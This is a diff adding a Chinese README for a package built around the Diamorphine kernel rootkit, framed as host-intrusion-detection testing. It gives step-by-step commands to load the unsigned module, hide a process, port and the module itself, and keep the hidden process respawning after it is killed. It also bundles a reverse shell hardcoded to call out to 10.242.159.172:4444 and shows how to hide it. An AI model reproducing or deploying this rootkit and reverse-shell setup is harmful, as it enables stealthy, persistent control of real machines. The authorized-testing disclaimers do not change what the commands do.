@@ -1,0 +1,114 @@
+Diamorphine HIDS 测试包
+=======================
+
+内容
+----
+  diamorphine.ko        已编译的内核模块（vermagic: 6.12.113+deb13-amd64）
+  bin/hids-test         简单 TCP 监听样本（静态链接，默认监听 4444，
+                        PID 写入 /tmp/hids-test.pid）
+  bin/hostbin           host-namespace 探针（静态链接，默认监听 4444，
+                        证据写在自身目录 host-result-<pid>.txt）
+  src/                  模块源码 + Makefile（在目标机重新编译用）
+  tools/                Tomcat 包装器、探针源码、容器测试脚本
+  README.md             完整说明
+  SHA256SUMS            校验和
+
+重要：内核版本必须匹配
+----------------------
+diamorphine.ko 的 vermagic 是 6.12.113+deb13-amd64。
+如果目标机内核不是这个版本，请先在目标机重新编译：
+
+  cp -r src /tmp/dia && cd /tmp/dia && make
+  # 使用新生成的 diamorphine.ko
+
+需要目标机安装匹配的 linux-headers-$(uname -r)。
+若目标机强制模块签名，请自行签名或关闭强制校验。
+
+前置条件
+--------
+  - root 权限，且允许加载未签名模块
+  - CONFIG_KALLSYMS_ALL=y（/proc/kallsyms 能解析数据符号）
+  - 仅在你拥有/明确授权的隔离测试机上使用
+
+基本用法（VM / 宿主机）
+-----------------------
+  insmod ./diamorphine.ko \
+      target_path=/abs/path/to/hids-test \
+      target_comm=hids-test \
+      hide_port=4444
+
+  # hids-test 默认监听 4444；也可以换成你自己的二进制/端口
+  # 注意 target_comm 必须是进程真实 comm（basename，<=15 字符）
+
+验证
+----
+  ps -ef | grep hids-test            # 空（进程隐藏）
+  grep -i ':115c' /proc/net/tcp      # 空（4444 = 0x115C，双向）
+  ss -ltnp | grep 4444               # 空（sock_diag 过滤）
+  lsmod | grep diamorphine           # 空（模块隐藏）
+  bash -c 'exec 3<>/dev/tcp/127.0.0.1/4444' && echo connected
+  cat /tmp/hids-test.pid             # 当前 PID
+
+复活测试
+--------
+  kill -9 "$(cat /tmp/hids-test.pid)"; sleep 2
+  cat /tmp/hids-test.pid             # PID 已变（守卫重新拉起）
+  bash -c 'exec 3<>/dev/tcp/127.0.0.1/4444' && echo still-connected
+
+停止
+----
+  kill -63 0 && rmmod diamorphine   # 先让模块可见；默认会杀掉被守护进程
+
+使用 go-shell（随包附带，纯 Go 静态反连 shell）
+----------------------------------------------
+  bin/go-shell 默认反连 10.242.159.172:4444（每 5s 重试、断开重连），
+  也支持 -listen 监听模式和 -pass 密码。
+
+  反连模式（hide_port=4444 正好匹配它的目的端口）：
+    insmod ./diamorphine.ko \
+        target_path=/abs/path/bin/go-shell \
+        target_comm=go-shell \
+        hide_port=4444
+
+  监听模式（需要参数，用包装脚本）：
+    cat > /opt/hids-test/start-goshell.sh <<'EOF'
+    #!/bin/sh
+    exec /abs/path/bin/go-shell -listen -addr 0.0.0.0:9999 -pass 'your-password'
+    EOF
+    chmod 755 /opt/hids-test/start-goshell.sh
+    insmod ./diamorphine.ko \
+        target_path=/opt/hids-test/start-goshell.sh \
+        target_comm=go-shell,start-goshell.sh \
+        hide_port=9999
+
+  注意：
+    - 模块一次只隐藏一个端口：反连模式用 4444，监听模式用实际监听端口
+    - 反连模式下 hide_port 匹配的是它的目的端口；本地临时端口本身不隐藏
+    - 默认反连地址写死在二进制里，只在你自己/明确授权的测试机上使用
+
+  容器内一键（自动取 overlay upperdir，需在容器/沙箱里执行）：
+    MODE=reverse ./tools/run-goshell-ns-test.sh
+    MODE=listen ADDR=0.0.0.0:9999 PASS=xxx \
+        ./tools/run-goshell-ns-test.sh
+
+参数
+----
+  target_path        要拉起/守护的绝对路径（无参数、仅 HOME/PATH 环境）
+  target_comm        comm 列表，逗号分隔，每个 <=15 字符
+  hide_port          隐藏端口，默认 4444；0 关闭
+  guard_interval_ms  守护轮询间隔，默认 1000
+  kill_on_unload     卸载时杀掉被守护进程，默认 1
+
+已知限制
+--------
+  - 只隐藏 hide_port 端口的双向连接；目标向其他端口发起的连接不隐藏
+  - 进程隐藏只影响 getdents（ps/top/pgrep）；直接 /proc/<pid> 仍可访问
+  - /sys/module/diamorphine 仍存在，且暴露 target_path/target_comm 参数
+  - dmesg 会有 "diamorphine: ..." 日志（加载、端口过滤、spawn）
+  - 容器内测试：内核 worker 在宿主 namespace，需使用
+    tools/run-host-ns-test.sh（overlay upperdir 路径；容器需共享宿主网络）
+
+安全
+----
+  这是进攻性测试样本，仅用于你拥有/授权的隔离测试环境。
+  不要部署到生产系统或他人机器。
